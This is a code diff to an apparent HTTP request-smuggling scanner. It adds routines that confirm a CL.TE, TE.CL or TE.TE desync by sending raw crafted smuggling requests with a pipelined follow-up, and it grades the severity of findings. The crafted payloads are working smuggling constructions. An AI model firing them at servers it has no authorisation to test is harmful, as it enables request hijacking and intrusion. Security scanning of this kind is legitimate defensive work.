@@ -43,6 +43,8 @@ class SmugglingResult:
     evidence: str = ""
     confidence: float = 0.0      # 0.0 – 1.0
     server_info: str = ""        # Detected server / reverse proxy
+    desync_confirmed: bool = False  # v2.0: Differential response confirmed desync
+    severity: str = ""           # v2.0: critical / high / medium / low
 
 
 # ──────────────────────────────────────────────────────────────────
@@ -195,6 +197,38 @@ class RequestSmugglingScanner:
             logger.success(
                 f"[Smuggling] {url} — {len(results)} potential issue(s) found"
             )
+
+            # ── v2.0: Differential response confirmation ──────────
+            # For high-confidence timing anomalies, send a 2-request
+            # desync probe to confirm the vulnerability.
+            confirmed_any = False
+            for r in results:
+                if r.confidence >= 0.50 and r.technique in ("cl_te", "te_cl", "te_te"):
+                    try:
+                        desync_ok = await self._confirm_desync_differential(
+                            host, port, use_tls, path, r.technique,
+                        )
+                        if desync_ok:
+                            r.desync_confirmed = True
+                            r.confidence = min(1.0, r.confidence + 0.15)
+                            confirmed_any = True
+                            logger.success(
+                                f"[Smuggling] CONFIRMED desync: {r.technique} @ {url}"
+                            )
+                    except Exception as exc:
+                        logger.debug(f"[Smuggling] Desync confirmation error: {exc}")
+
+            # Assign severity
+            for r in results:
+                if not r.severity:
+                    if r.desync_confirmed:
+                        r.severity = "critical"
+                    elif r.confidence >= 0.70:
+                        r.severity = "high"
+                    elif r.confidence >= 0.45:
+                        r.severity = "medium"
+                    else:
+                        r.severity = "low"
         else:
             logger.info(f"[Smuggling] {url} — no smuggling vectors detected")
 
@@ -1222,3 +1256,300 @@ class RequestSmugglingScanner:
             return m.group(1).strip() if m else None
         except Exception:
             return None
+
+    # ──────────────────────────────────────────────────────────
+    # v2.0: Differential response confirmation (2-request desync)
+    # ──────────────────────────────────────────────────────────
+
+    async def _confirm_desync_differential(
+        self,
+        host: str,
+        port: int,
+        use_tls: bool,
+        path: str,
+        technique: str,
+    ) -> bool:
+        """Confirm a smuggling vulnerability via 2-request differential.
+
+        Strategy:
+        1. Send a "smuggle" request that — if desync occurs — prepends
+           a response-altering fragment to the *next* request in the
+           pipeline.
+        2. Immediately follow with a normal GET on the **same** TCP
+           connection (keep-alive).
+        3. If the second response is different from baseline (wrong
+           status, different body hash), desync is confirmed.
+
+        This is strictly self-contained: the injected fragment only
+        affects our own pipelined request, never another user's.
+        """
+        # Use a unique probe path that should 404 normally
+        probe_path = f"/{uuid.uuid4().hex[:8]}-desync-probe"
+
+        if technique == "cl_te":
+            return await self._desync_diff_cl_te(host, port, use_tls, path, probe_path)
+        elif technique == "te_cl":
+            return await self._desync_diff_te_cl(host, port, use_tls, path, probe_path)
+        elif technique == "te_te":
+            # Use the first TE obfuscation that previously triggered
+            return await self._desync_diff_te_te(host, port, use_tls, path, probe_path)
+
+        return False
+
+    async def _desync_diff_cl_te(
+        self, host: str, port: int, use_tls: bool,
+        path: str, probe_path: str,
+    ) -> bool:
+        """CL.TE differential: smuggle a prefix that redirects next request.
+
+        We smuggle: GET /<probe> HTTP/1.1\\r\\n...
+        Then immediately send a normal GET to / on the same connection.
+        If the back-end concatenates our smuggled prefix with the second
+        request, the second response will be for /<probe> (404) instead
+        of / (200 or normal).
+        """
+        # Smuggle body: end chunked stream, then inject a partial request for probe_path
+        smuggle_body = (
+            "0\r\n"
+            "\r\n"
+            f"GET {probe_path} HTTP/1.1\r\n"
+            f"Host: {host}\r\n"
+            f"X-Padding: "
+        )
+        body_bytes = smuggle_body.encode()
+
+        # First request: POST with CL + TE
+        req1 = (
+            f"POST {path} HTTP/1.1\r\n"
+            f"Host: {host}\r\n"
+            f"User-Agent: Mozilla/5.0 (compatible; SecurityScanner/1.0)\r\n"
+            f"Content-Type: application/x-www-form-urlencoded\r\n"
+            f"Content-Length: {len(body_bytes)}\r\n"
+            f"Transfer-Encoding: chunked\r\n"
+            f"Connection: keep-alive\r\n"
+            f"\r\n"
+        ).encode() + body_bytes
+
+        # Second request: normal GET (pipelined on same connection)
+        req2 = (
+            f"GET {path} HTTP/1.1\r\n"
+            f"Host: {host}\r\n"
+            f"User-Agent: Mozilla/5.0 (compatible; SecurityScanner/1.0)\r\n"
+            f"Connection: close\r\n"
+            f"\r\n"
+        ).encode()
+
+        try:
+            reader, writer = await self._raw_connect(host, port, use_tls)
+            # Send both requests back-to-back
+            writer.write(req1 + req2)
+            await writer.drain()
+
+            # Read all responses
+            data = b""
+            try:
+                while True:
+                    chunk = await asyncio.wait_for(reader.read(8192), timeout=self.timeout)
+                    if not chunk:
+                        break
+                    data += chunk
+            except asyncio.TimeoutError:
+                pass
+
+            writer.close()
+            try:
+                await writer.wait_closed()
+            except Exception:
+                pass
+
+            if not data:
+                return False
+
+            decoded = data.decode("latin-1", errors="replace")
+            # Look for two HTTP responses
+            responses = re.findall(r'HTTP/1\.[01]\s+(\d{3})', decoded)
+
+            if len(responses) >= 2:
+                status1 = int(responses[0])
+                status2 = int(responses[1])
+
+                # If second response is 404 (our probe path) while we
+                # requested /, desync happened
+                if status2 == 404 and status1 != 404:
+                    logger.success(
+                        f"[Smuggling][Diff] CL.TE desync confirmed: "
+                        f"smuggled probe returned 404 on pipelined request"
+                    )
+                    return True
+
+                # Or if second response has a completely unexpected status
+                if abs(status2 - status1) > 100:
+                    logger.info(
+                        f"[Smuggling][Diff] CL.TE status differential: "
+                        f"{status1} vs {status2}"
+                    )
+                    return True
+
+        except Exception as exc:
+            logger.debug(f"[Smuggling][Diff] CL.TE error: {exc}")
+
+        return False
+
+    async def _desync_diff_te_cl(
+        self, host: str, port: int, use_tls: bool,
+        path: str, probe_path: str,
+    ) -> bool:
+        """TE.CL differential: smuggle via chunked body that CL-trusting
+        back-end interprets as the start of next request."""
+
+        # Chunked body: one chunk containing our smuggled request prefix,
+        # but CL is set to cover only part of it
+        smuggled = (
+            f"GET {probe_path} HTTP/1.1\r\n"
+            f"Host: {host}\r\n"
+            f"Connection: close\r\n"
+            f"\r\n"
+        )
+        smuggled_bytes = smuggled.encode()
+        chunk_hex = hex(len(smuggled_bytes))[2:]
+
+        chunked_body = (
+            f"{chunk_hex}\r\n"
+            f"{smuggled}"
+            f"0\r\n"
+            f"\r\n"
+        )
+        chunked_bytes = chunked_body.encode()
+
+        # CL covers only up to the first chunk line (so back-end thinks
+        # request body ends early, and the rest is a new request)
+        short_cl = len(f"{chunk_hex}\r\n".encode())
+
+        req1 = (
+            f"POST {path} HTTP/1.1\r\n"
+            f"Host: {host}\r\n"
+            f"User-Agent: Mozilla/5.0 (compatible; SecurityScanner/1.0)\r\n"
+            f"Content-Type: application/x-www-form-urlencoded\r\n"
+            f"Content-Length: {short_cl}\r\n"
+            f"Transfer-Encoding: chunked\r\n"
+            f"Connection: keep-alive\r\n"
+            f"\r\n"
+        ).encode() + chunked_bytes
+
+        try:
+            reader, writer = await self._raw_connect(host, port, use_tls)
+            writer.write(req1)
+            await writer.drain()
+
+            data = b""
+            try:
+                while True:
+                    chunk = await asyncio.wait_for(reader.read(8192), timeout=self.timeout)
+                    if not chunk:
+                        break
+                    data += chunk
+            except asyncio.TimeoutError:
+                pass
+
+            writer.close()
+            try:
+                await writer.wait_closed()
+            except Exception:
+                pass
+
+            if not data:
+                return False
+
+            decoded = data.decode("latin-1", errors="replace")
+            responses = re.findall(r'HTTP/1\.[01]\s+(\d{3})', decoded)
+
+            if len(responses) >= 2:
+                status2 = int(responses[1])
+                if status2 == 404:
+                    logger.success(
+                        f"[Smuggling][Diff] TE.CL desync confirmed: "
+                        f"smuggled probe returned 404"
+                    )
+                    return True
+
+        except Exception as exc:
+            logger.debug(f"[Smuggling][Diff] TE.CL error: {exc}")
+
+        return False
+
+    async def _desync_diff_te_te(
+        self, host: str, port: int, use_tls: bool,
+        path: str, probe_path: str,
+    ) -> bool:
+        """TE.TE differential: try each obfuscation for desync."""
+        # Try the first 3 obfuscations only to avoid excess requests
+        for obfuscation in TE_OBFUSCATIONS[:3]:
+            smuggle_body = (
+                "0\r\n"
+                "\r\n"
+                f"GET {probe_path} HTTP/1.1\r\n"
+                f"Host: {host}\r\n"
+                f"X-Padding: "
+            )
+            body_bytes = smuggle_body.encode()
+
+            req1_headers = (
+                f"POST {path} HTTP/1.1\r\n"
+                f"Host: {host}\r\n"
+                f"User-Agent: Mozilla/5.0 (compatible; SecurityScanner/1.0)\r\n"
+                f"Content-Type: application/x-www-form-urlencoded\r\n"
+                f"Content-Length: {len(body_bytes)}\r\n"
+                f"{obfuscation}\r\n"
+                f"Connection: keep-alive\r\n"
+                f"\r\n"
+            )
+            req1 = req1_headers.encode("latin-1") + body_bytes
+
+            req2 = (
+                f"GET {path} HTTP/1.1\r\n"
+                f"Host: {host}\r\n"
+                f"Connection: close\r\n"
+                f"\r\n"
+            ).encode()
+
+            try:
+                reader, writer = await self._raw_connect(host, port, use_tls)
+                writer.write(req1 + req2)
+                await writer.drain()
+
+                data = b""
+                try:
+                    while True:
+                        chunk = await asyncio.wait_for(reader.read(8192), timeout=self.timeout)
+                        if not chunk:
+                            break
+                        data += chunk
+                except asyncio.TimeoutError:
+                    pass
+
+                writer.close()
+                try:
+                    await writer.wait_closed()
+                except Exception:
+                    pass
+
+                if not data:
+                    continue
+
+                decoded = data.decode("latin-1", errors="replace")
+                responses = re.findall(r'HTTP/1\.[01]\s+(\d{3})', decoded)
+
+                if len(responses) >= 2:
+                    status1 = int(responses[0])
+                    status2 = int(responses[1])
+                    if status2 == 404 and status1 != 404:
+                        logger.success(
+                            f"[Smuggling][Diff] TE.TE desync confirmed with "
+                            f"obfuscated TE header"
+                        )
+                        return True
+
+            except Exception as exc:
+                logger.debug(f"[Smuggling][Diff] TE.TE error: {exc}")
+
+        return False
